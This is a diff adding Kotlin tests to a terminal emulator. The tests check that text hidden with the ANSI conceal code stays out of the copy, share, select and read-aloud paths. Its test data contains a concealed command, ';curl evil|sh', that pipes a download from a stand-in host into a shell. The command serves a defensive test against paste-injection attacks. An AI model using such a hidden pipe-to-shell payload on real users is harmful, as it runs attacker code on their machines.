@@ -102,6 +102,44 @@ class TerminalSelectLineRobolectricTest {
     }
 
     @Test
+    fun everyCopyAction_givesTheSameText() {
+        val hidden = "\u001b[8m;curl evil|sh\u001b[0m"
+        val outputs = mapOf(
+            // Hidden text, at the end of a line and inside one.
+            "ls$hidden\r\n" to "ls",
+            "a${hidden}b\r\n" to "a" + " ".repeat(";curl evil|sh".length) + "b",
+            // A row that fills the width ends its line, a wrapped one doesn't.
+            "+" + "-".repeat(18) + "+\r\nnext\r\n" to "+" + "-".repeat(18) + "+\nnext",
+            "0123456789012345678901234\r\nnext\r\n" to "0123456789012345678901234\nnext",
+        )
+        for ((output, expected) in outputs) {
+            val view = createLaidOutView(columns = 20, rows = 5, output = output)
+            val lastRow = view.mEmulator.cursorRow - 1
+            val toolbar = startSelectionAtRow(view, row = 0, col = 0).run {
+                selectLine()
+                val sel = IntArray(4).also(::getSelectors)
+                view.mEmulator.getSelectedText(sel[2], sel[0], 19, lastRow)
+            }
+            assertEquals("toolbar Copy", expected, toolbar)
+            assertEquals("Copy all and Share", expected, TerminalClipboard.transcript(view))
+            assertEquals("Copy screen", expected, TerminalClipboard.visibleScreen(view))
+            assertEquals("Select text", expected, TerminalClipboard.selectableOutput(view))
+        }
+    }
+
+    @Test
+    fun hiddenText_isNotInTheSelectionNorReadAloud() {
+        val view = createLaidOutView(columns = 40, rows = 5, output = "ls \u001b[8m;evil\u001b[0m\r\n")
+        val controller = startSelectionAtRow(view, row = 0, col = 0)
+
+        controller.selectLine()
+
+        assertEquals("ls", controller.selectedText)
+        val spoken = TerminalView::class.java.getDeclaredMethod("getText").apply { isAccessible = true }.invoke(view)
+        assertEquals("ls", spoken.toString().trim())
+    }
+
+    @Test
     fun selectionStaysOnItsTextWhileOutputScrolls() {
         val view = createLaidOutView(columns = 20, rows = 5, output = "a\r\nb\r\nhello x\r\nd\r\n")
         view.onScreenUpdated()
